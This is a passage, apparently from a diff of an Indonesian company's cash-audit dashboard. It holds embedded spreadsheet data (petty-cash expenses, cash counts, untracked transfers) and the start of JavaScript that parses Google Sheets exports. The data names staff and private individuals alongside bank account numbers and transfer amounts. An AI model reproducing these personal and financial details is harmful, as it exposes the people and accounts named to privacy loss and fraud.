"", "", "", "", "", "", "61", "ASURANSI MEGA", "BK 1794 AGI", "4.314", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "62", "ASURANSI MEGA", "BK 1873 AFW", "70.465", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "63", "ASURANSI MEGA", "BK 1832 ADE", "151.260", "05/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "64", "ASURANSI MEGA", "BK 1987 ST", "183.279", "09/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "65", "ASURANSI MEGA", "BK 1539 AFR", "13.197", "09/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "66", "ASURANSI MEGA", "BK 1936 ACI", "43.211", "09/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "67", "ASURANSI MEGA", "BK 1163 AGA", "22.296", "09/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "68", "ASURANSI MEGA", "BK 1585 AGC", "35.044", "09/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "69", "ASURANSI ACA", "BK 1060 NO", "9.153", "16/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "70", "ASURANSI ACA", "BK 1630 AGG", "10.729", "16/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "71", "ASURANSI ACA", "BK 1611 AEI", "4.630", "16/08/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "72", "ASURANSI ACA", "BK 1112 HDG", "50.970", "02/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "73", "ASURANSI ACA", "BK 54 UCA", "20.477", "06/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "74", "ASURANSI ACA", "BB 1788 WA", "44.655", "06/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "75", "ASURANSI ACA", "BK 1146 AGM", "3.960", "11/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "76", "ASURANSI SUNDAY", "BK 1084 AGU", "14.900", "1/9/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "77", "ASURANSI SUNDAY", "BK 1359 AGT", "34.271", "01/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "78", "ASURANSI SUNDAY", "BK 1855 AFB", "17.455", "02/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "79", "ASURANSI SUNDAY", "BK 1371 AGO", "34.272", "02/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "80", "ASURANSI SUNDAY", "BK 1318 DAY", "40.869", "02/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "81", "ASURANSI SUNDAY", "BK 18 MB", "27.672", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "82", "ASURANSI SUNDAY", "BK 18 MB", "93.871", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "83", "ASURANSI SUNDAY", "BK 1359 AGT", "26.394", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "84", "ASURANSI SUNDAY", "BK 1716 NT", "100.473", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "85", "ASURANSI HARTA", "BK 1147 PN", "75.844", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "86", "ASURANSI HARTA", "BK 1100 RAA", "31.715", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "87", "ASURANSI HARTA", "BK 1188 AZN", "61.711", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "88", "ASURANSI HARTA", "BK 8560 GW", "74.289", "5/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "89", "ASURANSI HARTA", "BK 1013 AFM", "34.704", "05/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "90", "ASURANSI TOB", "BK 1029 AGC", "56.757", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "91", "ASURANSI TOB", "BK 1481 AGM", "13.616", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "92", "ASURANSI ASKRIDA", "BK 1938 ADJ", "25.756", "25/9/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "93", "ASURANSI SOMPO", "BK 7091 WO", "0", "22/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "94", "ASURANSI SOMPO", "BK 1758 ADG", "31.079", "22/09/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "95", "ASURANSI SOMPO", "BK 1189 AGT", "14.696", "01/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "96", "ASURANSI SOMPO", "BK 1174 UIA", "42.354", "06/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "97", "ASURANSI SOMPO", "BK 1560 AGP", "27.672", "06/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "98", "ASURANSI SOMPO", "BK 1560 AFP", "2.639", "08/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "99", "ASURANSI SOMPO", "BK 1805 AHS", "230.557", "12/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "100", "ASURANSI SOMPO", "BK 8154 BMB", "17.029", "27/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "101", "ASURANSI SOMPO", "BK 1162 XAC", "12.772", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "102", "ASURANSI SOMPO", "BK 1094 ERO", "9.897", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "103", "ASURANSI SOMPO", "BK 1679 AGK", "1.171", "29/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "104", "ASURANSI SOMPO", "BK 7724 KI", "4.810", "2/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "105", "ASURANSI SAHABAT", "BK 1038 AGU", "65.561", "08/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "106", "ASURANSI SAHABAT", "BK 1830 AGG", "66.156", "08/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "107", "ASURANSI SAHABAT", "BK 1879 AGW", "4.864", "28/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "108", "ASURANSI SAHABAT", "BK 1849 AGH", "28.513", "30/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "109", "DAYA ADICIPTA WIHAYA", "BK 250", "13.433", "7/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "110", "ASURANSI PAN PASIFIC", "BK 111 MM", "26.597", "16/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "111", "ASURANSI PAN PASIFIC", "BK 1757 AGU", "80.427", "16/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "112", "ASURANSI PAN PASIFIC", "BK 111 HH", "17.029", "10/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "113", "ASURANSI PAN PASIFIC", "BK 1812 AGO", "39.593", "10/11/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "114", "ASURANSI RAKSA", "B 1785 RKS", "7.884", "21/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "115", "ASURANSI RAMAYANA", "26 LBR", "1.533.683", "26/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "116", "ASURANSI RAMAYANA", "8 LBR", "279.695", "26/10/2026"], ["", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "", "Total", "", "", "9.229.109"]], "428120591": [["BERITA ACARA"], [], ["Cash Opname di PT. Perintis Perkasa (Flamboyan) BP Per 17 November 2026"], [], ["No.", "Description", "Saldo Akhir di System", "Pengeluaran Yang Belum Dicatat", "Saldo Buku", "Opname", "Selisih"], ["1", "Laporan Pengeluaran Kas Kecil", "14.113.500", "9.229.109", "4.884.391", "4.884.400", "9,00"], ["Total", "", "14.113.500", "9.229.109", "4.884.391", "4.884.400", "9,00"], [], ["2", "Laporan Penerimaan Kasir 16/11/2026", "171.224", "-", "171.224", "171.300", "76"], ["3", "Laporan Penitipan Harian 16/11/2026", "300.000,00", "-", "300.000,00", "300.000,00", "-"], ["Total", "", "471.224", "-", "471.224", "471.300", "76"], [], ["Laporan Kas Besar dan Rekening Koran Bank :"], ["a", "Kas Besar", "471.224,00", "-", "471.224,00", "471.300,00", "76"], ["b", "BCA (022-7678-988)", "108.324.722,82", "-", "108.324.722,82", "374.513.097,82", "266.188.375,00"], ["Total", "", "108.795.946,82", "-", "108.795.946,82", "374.984.397,82", "266.188.451,00"], ["Per 17/11/2026 10:58"], [], ["No.", "Note :"], ["1", "Total lebih Rp 9 karena pembulatan"], ["1", "Total Pengeluaran yang belum dicatat Rp 9.229.109 (PPh 23 Rp 9.229.109)"], ["2", "Total lebih Rp 76 karena pembulatan"], ["a", "Total lebih Rp 76 karena pembulatan"], ["b", "Total transfer belum input Rp 266.188.375 (Tgl 09/11/2026 a/n Asuransi Astra Buana Rp 2.910.100, Tgl 11/11/2026 a/n Asuransi Bina Dana Rp 7.618.511, a.n Asuransi Astra Buana 1.524.562, Tgl 13/11/2026 a/n Asuransi Umum Mega Rp 76.889.532, Tgl 16/11/2026 a/n Rifqi Aulia Tanjung BK 8055 ABI Rp 300.000, a/n Asuransi Umum Mega Rp 174.943.765, a/n Rivaldo Perpulunge Rp 600.000, Muhammad Khoir Alh Rp 669.449, a/n Ancelina Hutabarat Rp 732.456)"], [], ["Demikian berita acara ini dibuat dengan keadaan yang sebenarnya dan dapat dipergunakan sebagai mana mestinya."], [], ["Medan, 17 November 2026"], [], ["", "Diperiksa Oleh :", "", "Disetujui Oleh :", "", "", "Diketahui Oleh :"], [], ["", "Rudi", "Harisun", "Muhammad Rifai", "Engelina J. Andilan", "", "Refan Rianto"], ["", "(Internal Audit)", "(Internal Audit)", "(Kepala Bengkel)", "(Kepala Administrasi)", "", "(Kasir)"]], "753648296": [["PENGELUARAN KAS KECIL"], ["Pengeluaran yang belum dicatat", "", "", "PECAHAN KAS KECIL"], ["Keterangan", "Jumlah", "", "Pecahan", "", "Lembar", "Total", "", "Tgl", "Sudah Setor Bank", "Ket Bank", "", "No", "Tgl", "Nama", "Jumlah (Rp)", "Keterangan", "Bank"], ["", "", "", "Rp100.000", "x", "62", "Rp6.200.000", "", "01/12/2026", "Rp50.000", "BCA", "", "1", "9/11/2026", "Mikael Tampu", "Rp1.000.000", "Transfer Belum Input", "BRI (065801000592309)"], ["", "", "", "Rp50.000", "x", "20", "Rp1.000.000", "", "", "", "", "", "2", "11/11/2026", "Sabungan Tampu", "Rp45.000.000", "Transfer Belum Input", "BRI (065801000592309)"], ["", "", "", "Rp20.000", "x", "0", "Rp0", "", "", "", "", "", "3", "11/11/2026", "Amelianda", "Rp70.000.000", "Transfer Belum Input", "BRI (065801000592309)"], ["", "", "", "Rp10.000", "x", "0", "Rp0", "", "", "", "", "", "4", "11/11/2026", "Fitriani", "Rp1.000.000", "Transfer Belum Input", "BRI (065801000592309)"], ["", "", "", "Rp5.000", "x", "2", "Rp10.000"], ["", "", "", "Rp2.000", "x", "1", "Rp2.000"], ["", "", "", "Rp1.000", "x", "1", "Rp1.000"], ["", "", "", "Rp500", "x", "0", "Rp0"], ["", "", "", "Rp200", "x", "0", "Rp0"], ["", "", "", "Rp100", "x", "0", "Rp0"], ["", "", "", "Total", "", "", "Rp7.213.000"], [], ["", "", "", "PECAHAN SALDO KAS BESAR (KASIR)"], ["", "", "", "Pecahan", "", "Lembar", "Total"], ["", "", "", "Rp100.000", "x", "1", "Rp100.000"], ["", "", "", "Rp50.000", "x", "5", "Rp250.000"], ["", "", "", "Rp20.000", "x", "5", "Rp100.000"], ["", "", "", "Rp10.000", "x", "4", "Rp40.000"], ["", "", "", "Rp5.000", "x", "8", "Rp40.000"], ["", "", "", "Rp2.000", "x", "4", "Rp8.000"], ["", "", "", "Rp1.000", "x", "3", "Rp3.000"], ["", "", "", "Rp500", "x", "0", "Rp0"], ["", "", "", "Rp200", "x", "9", "Rp1.800"], ["", "", "", "Rp100", "x", "11", "Rp1.100"], ["", "", "", "Subtotal", "", "", "Rp543.900"], [], ["", "", "", "PECAHAN KAS BESAR"], ["", "", "", "Pecahan", "", "Lembar", "Total"], ["", "", "", "Rp100.000", "x", "3", "Rp300.000"], ["", "", "", "Rp50.000", "x", "0", "Rp0"], ["", "", "", "Rp20.000", "x", "0", "Rp0"], ["", "", "", "Rp10.000", "x", "2", "Rp20.000"], ["", "", "", "Rp5.000", "x", "1", "Rp5.000"], ["", "", "", "Rp2.000", "x", "0", "Rp0"], ["", "", "", "Rp1.000", "x", "3", "Rp3.000"], ["", "", "", "Rp500", "x", "0", "Rp0"], ["", "", "", "Rp200", "x", "0", "Rp0"], ["", "", "", "Rp100", "x", "0", "Rp0"], ["", "", "", "Total", "", "", "Rp328.000"]], "1967433974": [["BERITA ACARA"], [], ["Cash Opname di PT. Perintis Perkasa (Otoxpert) Per 16 November 2026"], [], ["No", "Description", "Saldo akhir di system", "Pengeluaran yang belum dicatat", "Saldo Buku", "Opname", "Selisih"], ["1", "Laporan Pengeluaran Kas Kecil", "7.180.736", "-", "7.180.736", "7.756.900", "576.164,00"], ["Total", "", "7.180.736,00", "-", "7.180.736,00", "7.756.900,00", "576.164,00"], [], ["2", "Laporan Penerimaan Kasir 16/11/2026", "328.000,00", "-", "328.000,00", "328.000,00", "-"], ["Total", "", "328.000", "-", "328.000", "328.000", "-"], [], ["Laporan Kas Besar dan Rekening Bank :"], ["a", "Kas Besar", "328.000,00", "-", "328.000,00", "328.000,00", "-"], ["b", "BCA (022-589-9989)", "107.816.371,99", "-", "107.816.371,99", "107.813.871,99", "-2.500,00"], ["Total", "", "108.144.371,99", "-", "108.144.371,99", "108.141.871,99", "-2.500,00"], ["Per 16/11/2026 10:50"], [], ["No.", "Note :"], ["1", "Total lebih Rp 576.164 karena pembulatan"], ["b", "Total Kurang Rp 2.500 biaya transfer"], [], ["Demikian berita acara ini dibuat dengan keadaan yang sebenarnya dan dapat dipergunakan sebagai mana mestinya."], [], ["Medan, 16 November 2026"], [], ["", "Diperiksa Oleh :", "", "Disetujui Oleh :", "", "", "Diketahui Oleh :"], [], ["", "Rudi", "", "Edi Purwanto", "Rohani", "", "Christopher Fan"], ["", "(Internal Audit)", "", "(Kepala Bengkel)", "(Kepala Administrasi)", "", "(Kasir)"]]}</script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/exceljs/4.4.0/exceljs.min.js" defer></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js" defer></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf-autotable/3.8.2/jspdf.plugin.autotable.min.js" defer></script>
+<script>
+/* ===================== KONFIGURASI ===================== */
+const CFG={
+  pub:'https://docs.google.com/spreadsheets/d/e/2PACX-1vRJ0uJbTQ-EFzJYcaHeT_2TvfTqOlALMkdgfKSJcZsqFJjP0ZcSQtGMFf0JYPCYnnn-AjisGrSI1Oec/pub',
+  sheetId:'1nyqiLM376IE2IPejUNTaWh2IsbbxH-mBV1-OZXkAmTw',
+  server:'Google Sheets',tool:'get_values',
+  refreshMs:120000,
+  snapshotLabel:'9 Des 2026',
+  branches:[
+    {key:'adam-malik',label:'GR Adam Malik',ketGid:'1774325705',baGid:'1911261900',ketName:'Ket AM',baName:'Adam Malik'},
+    {key:'flamboyan',label:'GR Flamboyan',ketGid:'1380523279',baGid:'1042939181',ketName:'Ket PF',baName:'Flamboyan'},
+    {key:'body-repair',label:'Body Repair',ketGid:'1456749754',baGid:'428120591',ketName:'Ket BP',baName:'Body Repair'},
+    {key:'otoxpert',label:'Otoxpert',ketGid:'753648296',baGid:'1967433974',ketName:'Ket OX',baName:'Tritura'}
+  ]
+};
+/* ===================== UTIL ===================== */
+const $=s=>document.querySelector(s);
+const esc=s=>String(s==null?'':s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const r2=n=>Math.round((n+Number.EPSILON)*100)/100;
+function parseCSV(t){
+  const rows=[];let row=[],f='',q=false;
+  for(let i=0;i<t.length;i++){
+    const ch=t[i];
+    if(q){ if(ch==='"'){ if(t[i+1]==='"'){f+='"';i++} else q=false } else f+=ch }
+    else if(ch==='"') q=true;
+    else if(ch===','){row.push(f);f=''}
+    else if(ch==='\n'||ch==='\r'){ if(ch==='\r'&&t[i+1]==='\n')i++; row.push(f);rows.push(row);row=[];f='' }
+    else f+=ch;
+  }
+  if(f!==''||row.length){row.push(f);rows.push(row)}
+  return rows;
+}
+function parseNum(v){
+  if(v==null)return null;
+  let s=String(v).trim(); if(!s)return null;
+  s=s.replace(/Rp/gi,'').replace(/\s/g,'');
+  if(/^[-–—]*$/.test(s))return s===''?null:0;
+  const neg=s.startsWith('-')||/^\(.*\)$/.test(s);
+  s=s.replace(/[-–()]/g,'');
+  if(!/^[\d.,]+$/.test(s))return null;
+  const d=s.indexOf('.')>=0,k=s.indexOf(',')>=0;
+  if(d&&k){ if(s.lastIndexOf('.')>s.lastIndexOf(',')) s=s.replace(/,/g,''); else s=s.replace(/\./g,'').replace(',','.'); }
+  else if(d){ if(/^\d{1,3}(\.\d{3})+$/.test(s)) s=s.replace(/\./g,''); }
+  else if(k){ if(/^\d{1,3}(,\d{3}){2,}$/.test(s)) s=s.replace(/,/g,''); else s=s.replace(',','.'); }
+  const n=parseFloat(s); if(isNaN(n))return null;
+  return neg?-n:n;
+}
+const nf0=new Intl.NumberFormat('id-ID',{maximumFractionDigits:0});
+const nf2=new Intl.NumberFormat('id-ID',{minimumFractionDigits:2,maximumFractionDigits:2});
+const nfx=new Intl.NumberFormat('id-ID',{maximumFractionDigits:2});
+function fmt(n,dec){ if(n==null||Math.abs(n)<0.005)return '-'; return (dec?nf2:nf0).format(r2(n)); }
+function rp(n){ return 'Rp '+nfx.format(r2(n)); }
+const cell=(rows,r,c)=>{const x=rows[r]&&rows[r][c];return x==null?'':String(x).trim()};
+const acct=s=>{const m=/\(([^)]*)\)/.exec(s||'');return m?m[1].replace(/\D/g,''):''};
+const norm=s=>String(s||'').toLowerCase().replace(/\s+/g,' ').trim();
+/* ===================== PARSE SHEET "KET ..." ===================== */
+function findCols(rows,r,names){ /* cari kolom berdasarkan judul kolom di baris r */
+  const o={};(rows[r]||[]).forEach((v,c)=>{const n=norm(v);for(const k in names){if(o[k]==null&&names[k](n,c))o[k]=c}});return o}
+function parseKet(rows){
+  const out={expenses:[],kecil:[],kasir:[],besar:[],transfers:[],setoran:0,pph:null};
+  const N=rows.length;
+  /* --- pengeluaran: kolom dengan judul "Pengeluaran yang belum dicatat", jumlahnya di kolom berikutnya / berjudul Jumlah --- */
+  let eh=-1,ec=-1;
+  for(let r=0;r<N&&eh<0;r++)(rows[r]||[]).forEach((v,c)=>{if(eh<0&&/belum dicatat/.test(norm(v))){eh=r;ec=c}});
+  if(eh>=0){
+    let ac=ec+1;(rows[eh]||[]).forEach((v,c)=>{if(c>ec&&c<=ec+2&&/^jumlah/.test(norm(v)))ac=c});
+    for(let r=eh+1;r<N;r++){
+      const a=cell(rows,r,ec),b=parseNum(cell(rows,r,ac));
+      if(/total/i.test(a))break;
+      if(/pecahan/i.test(a))break;
+      if(a&&b!==null)out.expenses.push({ket:a,amt:b});
+    }
+  }
+  /* --- pecahan: judul kolom "Pecahan" dan "Lembar"; kas kecil/besar dikenali dari judul bagian di atasnya --- */
+  const heads=[];
+  for(let r=0;r<N;r++)(rows[r]||[]).forEach((v,c)=>{if(norm(v)==='pecahan')heads.push({r,c})});
+  heads.forEach((h,idx)=>{
+    const cols=findCols(rows,h.r,{lbr:(n,c)=>c>h.c&&n==='lembar'});
+    const lc=cols.lbr!=null?cols.lbr:h.c+2;
+    let kind=idx===0?'kecil':'besar';
+    for(let r=h.r-1;r>=Math.max(0,h.r-3);r--){const s=norm(cell(rows,r,h.c));if(/saldo kas besar|\(kasir\)/.test(s)){kind='kasir';break}if(/kas besar/.test(s)){kind='besar';break}if(/kas kecil/.test(s)){kind='kecil';break}}
+    for(let r=h.r+1;r<N;r++){
+      const s=cell(rows,r,h.c);
+      if(/total/i.test(s)||/pecahan/i.test(s))break;
+      const d=parseNum(s); if(d===null)continue;
+      out[kind].push({den:d,lbr:parseNum(cell(rows,r,lc))||0});
+    }
+  });
+  /* --- setoran: kolom berjudul "Sudah Setor Bank" --- */
+  let sh=-1,sc=-1;
+  for(let r=0;r<N&&sh<0;r++)(rows[r]||[]).forEach((v,c)=>{if(sh<0&&/setor/.test(norm(v))&&norm(v).length<30){sh=r;sc=c}});
+  out.setoranRows=[];
+  if(sh>=0){
+    let tcol=-1,bcol=-1;
+    (rows[sh]||[]).forEach((v,c)=>{const n=norm(v);if(c<sc&&c>=sc-2&&(n==='tgl'||n==='tanggal'))tcol=c;if(c>sc&&c<=sc+2&&/bank/.test(n)&&bcol<0)bcol=c});
+    for(let r=sh+1;r<N;r++){const s=parseNum(cell(rows,r,sc));if(s){out.setoran+=s;out.setoranRows.push({amt:s,tgl:tcol>=0?cell(rows,r,tcol):'',bank:bcol>=0?cell(rows,r,bcol):''})}}
+  }
+  /* --- transfer: judul kolom No, Tgl, Nama, Jumlah, Keterangan, Bank --- */
+  let th=-1,tc=null;
+  for(let r=0;r<N&&th<0;r++){
+    const f=findCols(rows,r,{nama:n=>n==='nama'});
+    if(f.nama==null)continue;
+    let tg=null;(rows[r]||[]).forEach((v,c)=>{const n=norm(v);if(c<f.nama&&(n==='tgl'||n==='tanggal'))tg=c});
+    if(tg!=null){th=r;tc={nama:f.nama,tgl:tg}}
+  }
+  if(th>=0){
+    const f=findCols(rows,th,{no:(n,c)=>n==='no'&&c<tc.tgl,jml:(n,c)=>/^jumlah/.test(n)&&c>tc.nama,ket:(n,c)=>n==='keterangan'&&c>tc.nama,bank:(n,c)=>n==='bank'&&c>tc.nama});
+    for(let r=th+1;r<N;r++){
+      const tgl=cell(rows,r,tc.tgl),amt=parseNum(cell(rows,r,f.jml)),ket=f.ket!=null?cell(rows,r,f.ket):'';
+      if(amt&&tgl&&(!ket||/belum/i.test(ket)))out.transfers.push({no:f.no!=null?cell(rows,r,f.no):'',tgl,nama:cell(rows,r,tc.nama),amt,ket,bank:f.bank!=null?cell(rows,r,f.bank):''});
+    }
+  }
+  /* --- PPh 23: judul kolom Nama + (PPh23 | Nominal), berurutan tanpa kolom kosong --- */
+  {
+    let best=null;
+    for(let r=0;r<N&&!best;r++){
+      const row=rows[r]||[];
+      row.forEach((v,c)=>{
+        if(best||norm(v)!=='nama')return;
+        const cols=[];
+        for(let k=c;k<row.length&&norm(row[k]);k++){
+          const n=norm(row[k]);
+          let key=null;
+          if(k===c)key='nama';else if(/polisi/.test(n))key='polisi';else if(/tgl.*invoice/.test(n))key='tglinv';else if(/no.*invoice/.test(n))key='noinv';else if(/^(pph ?23|nominal)$/.test(n))key='amt';else if(/^tgl/.test(n))key='tgl';else key='x'+k;
+          cols.push({key,c:k,title:String(row[k]).trim()});
+        }
+        if(cols.some(x=>x.key==='amt'))best={r,c,cols};
+      });
+    }
+    if(best){
+      const ac=best.cols.find(x=>x.key==='amt').c,noC=best.c-1,items=[];let sheetTotal=null;
+      for(let r=best.r+1;r<N;r++){
+        const lab=cell(rows,r,noC)+' '+cell(rows,r,best.c);
+        if(/total/i.test(lab)){sheetTotal=parseNum(cell(rows,r,ac));break}
+        const nama=cell(rows,r,best.c);if(!nama)continue;
+        const it={};best.cols.forEach(x=>{it[x.key]=cell(rows,r,x.c)});it.amt=parseNum(it.amt)||0;items.push(it);
+      }
+      out.pph={cols:best.cols.map(x=>({key:x.key,title:x.title})),rows:items,total:r2(items.reduce((s,x)=>s+x.amt,0)),sheetTotal};
+    }
+  }
+  /* --- Keterangan Selisih: judul "Keterangan Selisih", lalu kolom No | Keterangan | Jumlah --- */
+  out.ex={};
+  {let tr=-1,tc=0;
+    for(let r=0;r<N&&tr<0;r++)(rows[r]||[]).forEach((v,c)=>{if(tr<0&&/^keterangan selisih/.test(norm(v))){tr=r;tc=c}});
+    if(tr>=0){
+      let hr=-1,f=null;
+      for(let r=tr;r<=tr+3&&r<N&&hr<0;r++){const g=findCols(rows,r,{no:(n,c)=>(n==='no'||n==='no.')&&c>=tc,ket:(n,c)=>n==='keterangan'&&c>=tc,jml:(n,c)=>/^jumlah/.test(n)&&c>=tc});if(g.no!=null&&g.ket!=null&&g.jml!=null){hr=r;f=g}}
+      if(hr>=0)for(let r=hr+1;r<N;r++){
+        const no=cell(rows,r,f.no).toLowerCase(),ket=cell(rows,r,f.ket),amt=parseNum(cell(rows,r,f.jml));
+        if(!no&&!ket&&amt==null){if(r>hr+1)break;else continue}
+        if(!no||!ket||!amt)continue;
+        (out.ex[no]=out.ex[no]||[]).push({ket,amt:Math.abs(amt)});
+      }
+    }
+  }
+  return out;
+}
+/* ===================== PARSE SHEET BERITA ACARA ===================== */
+function parseBA(rows){
+  const o={title:'',per:'',medan:'',kk:null,pen:null,pit:null,ksr:null,penAll:[],pitAll:[],kb:null,banks:[],notes:[],closing:'',sig:[],warn:[],top:[]};
+  let grp=[];const closeGrp=()=>{if(grp.length)o.top.push(grp);grp=[]};
+  let mode='top',i=0;
+  /* kolom dikenali dari judul kolom: No., Description, Saldo akhir di sistem, Pengeluaran yang belum dicatat */
+  let cNo=0,cDs=1,cC=2,cD=3,cO=-1,nNo=0,nTx=1;
+  for(let r=0;r<rows.length;r++){
+    const f=findCols(rows,r,{no:n=>n==='no.'||n==='no',ds:n=>n==='description'||n==='deskripsi',c:n=>/saldo akhir/.test(n),d:n=>/pengeluaran/.test(n),o:n=>n==='opname'});
+    if(f.no!=null&&f.ds!=null&&f.c!=null){cNo=f.no;cDs=f.ds;cC=f.c;if(f.d!=null)cD=f.d;if(f.o!=null)cO=f.o;break}
+  }
+  const firstTxt=r=>{const x=(rows[r]||[]).find(v=>String(v==null?'':v).trim());return x==null?'':String(x).trim()};
+  for(i=0;i<rows.length;i++){
+    const a=cell(rows,i,cNo),b=cell(rows,i,cDs),ft=firstTxt(i);
+    if(/^cash opname/i.test(ft)){o.title=ft;continue}
+    if(/^per\s/i.test(ft)){o.per=ft;continue}
+    if(/^medan/i.test(ft)){o.medan=ft;continue}
+    if(/^demikian/i.test(ft)){o.closing='';continue}
+    if(/^laporan kas besar/i.test(ft)){closeGrp();mode='bank';continue}
+    if(mode==='top'&&/^total$/i.test(ft)){closeGrp();continue}
+    {const f=findCols(rows,i,{no:n=>n==='no.'||n==='no',tx:n=>/^note/.test(n)});if(f.no!=null&&f.tx!=null){mode='notes';nNo=f.no;nTx=f.tx;continue}}
+    if((rows[i]||[]).some(v=>/diperiksa oleh/i.test(String(v||'')))){o.sigAt=i;break}
+    if(mode==='notes'){ const na=cell(rows,i,nNo),nb=cell(rows,i,nTx); if(na&&nb)o.notes.push({no:na,text:nb}); continue }
+    if(mode==='top'&&/^\d+$/.test(a)&&b){
+      const row={no:a,desc:b,c:parseNum(cell(rows,i,cC))||0,d:parseNum(cell(rows,i,cD))||0,opn:cO>=0?parseNum(cell(rows,i,cO)):null};
+      if(/kas kecil/i.test(b)){row.k='kk';if(!o.kk)o.kk=row}else if(/penerimaan/i.test(b)){row.k='pen';o.penAll.push(row);if(!o.pen)o.pen=row}else if(/penitipan/i.test(b)){row.k='pit';o.pitAll.push(row);if(!o.pit)o.pit=row}else if(/saldo kas besar|\(kasir\)/i.test(b)){row.k='ksr';if(!o.ksr)o.ksr=row}
+      grp.push(row);
+    }
+    if(mode==='bank'&&/^[a-z]$/i.test(a)&&b){
+      const row={no:a,desc:b,c:parseNum(cell(rows,i,cC))||0,d:0};
+      if(!o.kb&&/kas besar/i.test(b))o.kb=row; else o.banks.push(row);
+    }
+  }
+  if(o.sigAt!=null){
+    const hr=rows[o.sigAt],heads=[];
+    hr.forEach((v,c)=>{if(/oleh/i.test(v||''))heads.push({c,t:String(v).trim().replace(/\s*:$/,'')})});
+    let rr=-1; for(let r=o.sigAt+1;r<rows.length;r++){ if(rows[r].some(v=>/^\(.+\)$/.test(String(v||'').trim()))){rr=r;break} }
+    if(rr>0){
+      let nr=rr-1; while(nr>o.sigAt&&!rows[nr].some(v=>String(v||'').trim()))nr--;
